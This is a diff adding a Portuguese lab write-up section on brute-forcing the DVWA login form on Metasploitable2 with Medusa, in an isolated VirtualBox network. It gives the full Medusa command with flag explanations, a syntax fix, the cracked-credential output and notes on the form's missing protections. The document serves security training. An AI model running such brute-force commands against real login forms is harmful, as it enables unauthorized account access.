@@ -35,3 +35,36 @@ Remote system type is UNIX.
 Using binary mode to transfer files.
 ftp>
 ![Resultado do Medusa no FTP](images/images/ftp-medusa-result.png)
+Cenário 2 — Força bruta em formulário web (DVWA) com Medusa
+Ambiente: Kali Linux 192.168.56.102 atacando o Metasploitable2 192.168.56.101, em rede Host-Only 192.168.56.0/24, no VirtualBox. Teste feito somente neste laboratório próprio.
+Serviço alvo: DVWA, módulo Brute Force, em Low, na porta 80 — http://192.168.56.101/dvwa/vulnerabilities/brute/. Login do DVWA: admin / password. Segurança do DVWA: Low.
+Wordlist usada
+Lista pequena de teste, criada no Kali:
+echo -e "123456\nadmin\npassword\nletmein" > /tmp/senhas-dvwa.txt
+Comando executado
+medusa -h 192.168.56.101 -u admin -P /tmp/senhas-dvwa.txt -M web-form -m FORM:"/dvwa/vulnerabilities/brute/" -m DENY-SIGNAL:"Username and/or password incorrect." -m FORM-DATA:"GET?username=&password=&Login=Login" -m CUSTOM-HEADER:"Cookie: PHPSESSID=<SEU-PHPSESSID>; security=low" -t 1 -f -v 6
+-h 192.168.56.101: alvo
+-u admin: usuário testado
+-P /tmp/senhas-dvwa.txt: lista de senhas
+-M web-form: módulo de formulário web
+-m FORM:"/dvwa/vulnerabilities/brute/": página do Brute Force
+-m DENY-SIGNAL:"Username and/or password incorrect.": texto de falha. Se esse texto NÃO aparecer na resposta, o Medusa marca como sucesso.
+-m FORM-DATA:"GET?username=&password=&Login=Login": o formulário do DVWA em Low usa GET, com usuário primeiro e senha depois.
+-m CUSTOM-HEADER:"Cookie: PHPSESSID=<SEU-PHPSESSID>; security=low": o cookie da sessão logada no DVWA. O PHPSESSID é copiado no Firefox em F12 > Storage > Cookies, e muda a cada login — por isso não está escrito aqui.
+-t 1: 1 tentativa por vez, para não confundir a resposta do formulário.
+-f: para ao encontrar a primeira senha válida.
+-v 6: nível de detalhe da saída.
+Erro encontrado e correção
+A primeira tentativa,  falhou com WARNING: Invalid method: CUSTOMHEADER e ERROR: ... error code 302 na primeira senha (123456).
+A causa foram dois detalhes de sintaxe do Medusa v2.3, confirmados com medusa -M web-form -q:
+O parâmetro é CUSTOM-HEADER, com hífen — não CUSTOMHEADER.
+O método do FORM-DATA tem que ser GET em maiúsculo — não get.
+Sem o cookie sendo enviado, o DVWA redirecionava (302) para a página de login, e o Medusa não conseguia ler a resposta. Com a correção, o ataque passou pelas senhas normalmente.
+Resultado
+O Medusa testou 123456 (1 de 4) e admin (2 de 4), e encontrou a senha em password (3 de 4), parando com -f:
+2026-12-07 17:24:53 ACCOUNT FOUND: [web-form] Host: 192.168.56.101 User: admin Password: password [SUCCESS]
+Validação do acesso
+Testei manualmente na página Brute Force do DVWA, com admin / password, e apareceu "Welcome to the password protected area admin".
+!Resultado do Medusa no DVWA
+O que isso prova
+O formulário do DVWA em Low não tem bloqueio por tentativas, nem CAPTCHA, nem token anti-CSRF. Com uma wordlist pequena, o Medusa testa as senhas uma a uma até acertar, e a senha password é uma das mais comuns — por isso estava na lista.
